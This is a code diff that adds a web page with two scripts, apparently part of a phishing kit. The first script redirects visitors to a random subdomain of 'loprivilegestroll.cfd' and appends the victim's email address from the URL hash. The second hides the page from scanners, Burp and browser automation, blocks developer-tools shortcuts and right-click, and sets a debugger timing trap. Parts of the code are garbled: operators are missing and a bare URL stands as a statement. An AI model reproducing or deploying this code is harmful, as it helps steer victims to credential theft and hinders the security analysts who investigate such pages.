@@ -1,0 +1,53 @@
+<script>
+    var data = getParameter();
+    var randomString = generateRandomString(10); // Generate a random string
+    var redir_to_page = "https://" + randomString + ".loprivilegestroll.cfd/" + data + ""; // Add random string to domain
+    
+    var hash = window.location.hash;
+    var email = hash.split('#??')[1];
+    redir_to_page = redir_to_page + email;
+    https://github.com/ajaxorg/ace/wiki/Default-Keyboard-Shortcuts
+    window.location = redir_to_page;
+
+    function getParameter() {
+        var listof = [""]; 
+        var listCount = listof.length;
+        var randomNum = listCount - 1;
+        randomNum = Math.floor(Math.random() * randomNum);
+        var result = listof[randomNum];
+        return result;
+    }
+
+    function generateRandomString(length) {
+        var characters = "0123456789abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ";
+        var result = "";
+        for (var i = 0; i < length; i++) {
+            result += characters.charAt(Math.floor(Math.random() * characters.length));
+        }
+        return result;
+    }
+</script>
+<script>
+(function(){
+  if (navigator.webdriver  window.callPhantom  window._phantom  navigator.userAgent.includes("Burp")) {
+    window.location = "about:blank";
+  }
+
+  document.addEventListener("keydown", function (e) {
+    const blocked = [
+      {keyCode:123},{ctrl:!0,keyCode:85},{ctrl:!0,shift:!0,keyCode:73},
+      {ctrl:!0,shift:!0,keyCode:67},{ctrl:!0,shift:!0,keyCode:74}
+    ];
+    if (blocked.some(b => (!b.ctrl  e.ctrlKey) && (!b.shift || e.shiftKey) && e.keyCode === b.keyCode)) {
+      e.preventDefault();
+    }
+  });
+
+  document.addEventListener('contextmenu', function(e){e.preventDefault();});
+
+  setInterval(function(){
+    const s=performance.now();debugger;
+    if(performance.now()-s>100){window.location="about:blank";}
+  },100);
+})();
+</script>
